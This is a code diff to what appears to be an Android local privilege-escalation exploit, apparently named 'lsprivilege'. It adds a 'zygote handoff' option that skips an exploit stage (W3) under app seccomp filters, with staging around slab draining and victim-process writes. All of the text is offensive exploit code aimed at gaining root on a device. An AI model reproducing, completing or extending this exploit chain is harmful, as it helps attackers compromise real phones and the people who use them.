@@ -33,6 +33,7 @@
 #include "session/root_preflight.hpp"
 #include "session/runtime_config.h"
 #include "session/victim_process.hpp"
+#include "session/zygote_handoff.h"
 #include "support/fatal_error.hpp"
 #include "support/run_state.hpp"
 
@@ -267,6 +268,11 @@ namespace lsprivilege::session::backend {
          * probe to tell [target] from [target+8]. */
             if (!attack::process_has_seccomp()) {
                 pr_success("no app seccomp filter (adb/shell flow); skipping W3\n");
+                seccomp_ok = 1;
+                return true;
+            }
+            if (zygote::selected()) {
+                pr_success("zygote handoff selected; skipping W3\n");
                 seccomp_ok = 1;
                 return true;
             }
@@ -541,6 +547,13 @@ namespace lsprivilege::session::backend {
 
         /* W2+W3 as a retryable chain: a missed W3 write or probe can kill the
          * child, so respawn and redo. */
+        if (session.profile.zygote_enabled() && attack::process_has_seccomp()) {
+            if (config::runtime_config_snapshot().zygote_exec_available())
+                pr_info("zygote handoff available; W3 will be skipped\n");
+            else
+                pr_warning("zygote handoff requested but helper is unavailable; "
+                           "falling back to W3\n");
+        }
         attack::slab_drain();
         attack::timer_mark("pre-W2 drain");
         victim::w2_stage_context w2_context = {.pipes = session.victim};
